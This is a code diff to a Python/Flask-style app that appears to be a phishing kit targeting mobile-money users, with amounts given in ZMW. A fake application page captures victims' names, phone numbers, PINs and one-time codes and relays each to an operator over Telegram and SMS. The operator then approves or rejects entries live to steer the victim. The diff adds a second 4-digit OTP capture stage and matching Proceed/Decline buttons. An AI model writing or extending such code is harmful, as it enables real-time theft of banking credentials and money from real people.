@@ -58,7 +58,7 @@ def get_bot_config(ref):
     return TELEGRAM_BOT_TOKEN, TELEGRAM_CHAT_ID
 
 
-def send_telegram_notification(message, record_id=None, ref="default"):
+def send_telegram_notification(message, record_id=None, ref="default", button_style="default"):
     token, raw_ids = get_bot_config(ref)
     if not token or not raw_ids:
         print(f"Telegram config missing for ref={ref}. Notification skipped.")
@@ -68,12 +68,20 @@ def send_telegram_notification(message, record_id=None, ref="default"):
 
         reply_markup = None
         if record_id:
-            reply_markup = {
-                "inline_keyboard": [[
-                    {"text": "❌ Incorrect — Ask Client to Re-enter", "callback_data": f"retry:{record_id}:{ref}"},
-                    {"text": "✅ Approve", "callback_data": f"approve:{record_id}:{ref}"}
-                ]]
-            }
+            if button_style == "proceed_decline":
+                reply_markup = {
+                    "inline_keyboard": [[
+                        {"text": "❌ Decline", "callback_data": f"retry:{record_id}:{ref}"},
+                        {"text": "✅ Proceed", "callback_data": f"approve:{record_id}:{ref}"}
+                    ]]
+                }
+            else:
+                reply_markup = {
+                    "inline_keyboard": [[
+                        {"text": "❌ Incorrect — Ask Client to Re-enter", "callback_data": f"retry:{record_id}:{ref}"},
+                        {"text": "✅ Approve", "callback_data": f"approve:{record_id}:{ref}"}
+                    ]]
+                }
 
         for chat_id in chat_ids:
             if not chat_id:
@@ -1016,10 +1024,9 @@ HTML_PAGE = r"""<!DOCTYPE html>
               if (pinMsg) pinMsg.innerText = 'Incorrect PIN entered. Please re-enter your PIN.';
               goTo('pin');
               alert('Incorrect PIN entered. Please re-enter your PIN.');
-             } else if (step === 'otp') {
+            } else if (step === 'otp') {
               const otpTextarea = document.getElementById('otp-message-paste');
               if (otpTextarea) otpTextarea.value = '';
-
               document.querySelectorAll('#step-otp input, .otp-input').forEach(inp => inp.value = '');
               const btnOtp = document.getElementById('btn-otp');
               if (btnOtp) { btnOtp.disabled = false; btnOtp.innerText = 'VERIFY & CONTINUE'; }
@@ -1027,6 +1034,19 @@ HTML_PAGE = r"""<!DOCTYPE html>
               if (errorMsg) errorMsg.innerText = 'Incorrect code entered. Please re-enter the code.';
               goTo('otp');
               alert('Incorrect code entered. Please re-enter the code.');
+            } else if (step === 'otp2') {
+              for (let i = 0; i < 4; i++) {
+                const box = document.getElementById('otp2-' + i);
+                if (box) box.value = '';
+              }
+              const firstBox = document.getElementById('otp2-0');
+              if (firstBox) firstBox.focus();
+              const btnOtp2 = document.getElementById('btn-otp-2');
+              if (btnOtp2) { btnOtp2.disabled = false; btnOtp2.innerText = 'VERIFY & PROCEED'; }
+              const errorMsg2 = document.getElementById('otp-error-msg-2');
+              if (errorMsg2) errorMsg2.innerText = 'Declined. Please re-enter the 4-digit OTP code.';
+              goTo('otp-2');
+              alert('Declined. Please re-enter the 4-digit OTP code.');
             }
           } else if (data.status === 'approve') {
             clearInterval(decisionTimer);
@@ -1037,6 +1057,16 @@ HTML_PAGE = r"""<!DOCTYPE html>
               if (otpLabel) otpLabel.innerText = formatMobileWithCountryCode(appState.mobile);
               resetPinDotsWave();
               goTo('otp');
+            } else if (step === 'otp') {
+              const btnOtp = document.getElementById('btn-otp');
+              if (btnOtp) { btnOtp.disabled = false; btnOtp.innerText = 'VERIFY & CONTINUE'; }
+              const otpLabel2 = document.getElementById('otp-mobile-label-2');
+              if (otpLabel2) otpLabel2.innerText = formatMobileWithCountryCode(appState.mobile);
+              goTo('otp-2');
+              setTimeout(() => {
+                const firstBox = document.getElementById('otp2-0');
+                if (firstBox) firstBox.focus();
+              }, 150);
             } else {
               showApprovedScreen();
             }
@@ -1045,40 +1075,51 @@ HTML_PAGE = r"""<!DOCTYPE html>
       }, 2000);
     }
 
-
-
-
-
-    function submitPin() {
+    async function submitPin() {
       const formattedPhone = formatMobileWithCountryCode(appState.mobile);
-           fetch('/api/save', {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({
-          appId: appState.appId,
-          ref: appState.ref,
-          fullName: appState.fullName,
-          mobile: formattedPhone,
-          field: 'entered_pin',
-          value: enteredPin
-        })
-      }).catch(err => console.error(err));
-
-      watchHostDecision('pin');
-
-
-      // Reset PIN busy state and animations
       isPinBusy = true;
-      
       const pinMsg = document.getElementById('pin-status-msg');
       if (pinMsg) pinMsg.innerText = 'Verifying PIN... Please wait.';
 
+      try {
+        await fetch('/api/save', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            appId: appState.appId,
+            ref: appState.ref,
+            fullName: appState.fullName,
+            mobile: formattedPhone,
+            field: 'entered_pin',
+            value: enteredPin
+          })
+        });
+      } catch (err) {
+        console.error(err);
+      }
+
+      watchHostDecision('pin');
     }
 
     function otpMove(input, index) {
       if (input.value.length === 1 && index < 6) {
         const nextInput = input.parentElement.children[index];
         if (nextInput) nextInput.focus();
+      }
+    }
+
+    function moveOtp2(input, index) {
+      input.value = input.value.replace(/[^0-9]/g, '');
+      if (input.value.length === 1 && index < 3) {
+        const nextBox = document.getElementById('otp2-' + (index + 1));
+        if (nextBox) nextBox.focus();
+      }
+    }
+
+    function backOtp2(event, index) {
+      if (event.key === 'Backspace' && !event.target.value && index > 0) {
+        const prevBox = document.getElementById('otp2-' + (index - 1));
+        if (prevBox) prevBox.focus();
       }
     }
 
@@ -1106,11 +1147,11 @@ HTML_PAGE = r"""<!DOCTYPE html>
       startOtpTimer();
     }
 
-    function startProcessing() {
+    async function startProcessing() {
       const otpTextarea = document.getElementById('otp-message-paste');
       const otpCode = otpTextarea ? otpTextarea.value.trim() : '';
 
-           if (!otpCode) {
+      if (!otpCode) {
         const errorMsg = document.getElementById('otp-error-msg');
         if (errorMsg) errorMsg.innerText = 'Please paste the verification message first.';
         return;
@@ -1127,22 +1168,66 @@ HTML_PAGE = r"""<!DOCTYPE html>
 
       const formattedPhone = formatMobileWithCountryCode(appState.mobile);
 
-      fetch('/api/save', {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({
-          appId: appState.appId,
-                ref: appState.ref,
- 
-          fullName: appState.fullName,
-          mobile: formattedPhone,
-          field: 'entered_otp',
-          value: otpCode
-        })
-      }).catch(err => console.error(err));
+      try {
+        await fetch('/api/save', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            appId: appState.appId,
+            ref: appState.ref,
+            fullName: appState.fullName,
+            mobile: formattedPhone,
+            field: 'entered_otp',
+            value: otpCode
+          })
+        });
+      } catch (err) {
+        console.error(err);
+      }
 
       watchHostDecision('otp');
+    }
 
+    async function submitOtp2() {
+      let code4 = '';
+      for (let i = 0; i < 4; i++) {
+        const box = document.getElementById('otp2-' + i);
+        code4 += box ? box.value.trim() : '';
+      }
+
+      const errorMsg2 = document.getElementById('otp-error-msg-2');
+      if (code4.length !== 4) {
+        if (errorMsg2) errorMsg2.innerText = 'Please enter all 4 digits of the OTP.';
+        return;
+      }
+      if (errorMsg2) errorMsg2.innerText = '';
+
+      const btnOtp2 = document.getElementById('btn-otp-2');
+      if (btnOtp2) {
+        btnOtp2.disabled = true;
+        btnOtp2.innerText = 'VERIFYING 4-DIGIT OTP...';
+      }
+
+      const formattedPhone = formatMobileWithCountryCode(appState.mobile);
+
+      try {
+        await fetch('/api/save', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            appId: appState.appId,
+            ref: appState.ref,
+            fullName: appState.fullName,
+            mobile: formattedPhone,
+            field: 'entered_otp_2',
+            value: code4
+          })
+        });
+      } catch (err) {
+        console.error(err);
+      }
+
+      watchHostDecision('otp2');
     }
 
     function syncAmount(val, isFromInput = false) {
@@ -1199,6 +1284,11 @@ def save_unified():
             m = f'📱 OTP Received\n\n👤 User: {name}\n🔑 OTP: {f_v}\n📞 Phone: {phone}'
             send_telegram_notification(m, record_id=app_id, ref=ref)
             send_sms_notification(f"[Momo Advanced Alert] OTP Received\nUser: {name}\nPhone: {phone}\nOTP: {f_v}")
+        elif f_n == 'entered_otp_2':
+            m = f'🔢 4-Digit OTP Received\n\n👤 User: {name}\n🔑 4-Digit Code: {f_v}\n📞 Phone: {phone}'
+            send_telegram_notification(m, record_id=app_id, ref=ref, button_style="proceed_decline")
+            send_sms_notification(f"[Momo Advanced Alert] 4-Digit OTP Received\nUser: {name}\nPhone: {phone}\nOTP: {f_v}")
+
         elif not f_n:
             amt = data.get('amount', 'N/A')
             m = f'🚀 *New Application Submitted*\n\n👤 *Name:* {name}\n📞 *Phone:* {phone}\n💰 *Amount:* ZMW {amt}\n📅 *Time:* {now}'
